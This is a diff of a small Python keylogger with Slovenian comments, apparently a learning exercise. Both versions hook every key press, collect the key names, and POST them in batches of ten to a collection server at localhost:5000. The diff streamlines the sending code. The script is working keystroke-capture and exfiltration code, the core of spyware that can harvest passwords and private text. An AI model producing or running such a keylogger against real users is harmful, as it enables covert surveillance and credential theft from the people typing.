@@ -1,34 +1,17 @@
-import keyboard
-import requests
-import threading
+import keyboard, requests
 
-BUFFER_SIZE = 10
-SERVER_URL = "http://localhost:5000/data"
-
-buffer = []
-
-
-def send_request(url, keys):
-    try:
-        requests.post(url, json={"keys": keys}, timeout=3)
-    except Exception as e:
-        print("Napaka pri pošiljanju:", e)
-
+log = []
 
 def on_key_press(event):
-    global buffer
-    buffer.append(event.name)
-
-    if len(buffer) >= BUFFER_SIZE:
-        keys_to_send = buffer.copy()
-        buffer.clear()
-
-        thread = threading.Thread(
-            target=send_request,
-            args=(SERVER_URL, keys_to_send)
+    print(event)
+    log.append(event.name)   # ← brez {}
+#pošilja seznam 10 tipk
+    if len(log) >= 10:
+        response = requests.post('http://localhost:5000/data',
+            json={'keys': log}
         )
-        thread.start()
-
-
+        log.clear()
+#beleži tipke
 keyboard.on_press(on_key_press)
-keyboard.wait("esc")
+#ustavi program
+keyboard.wait('esc')
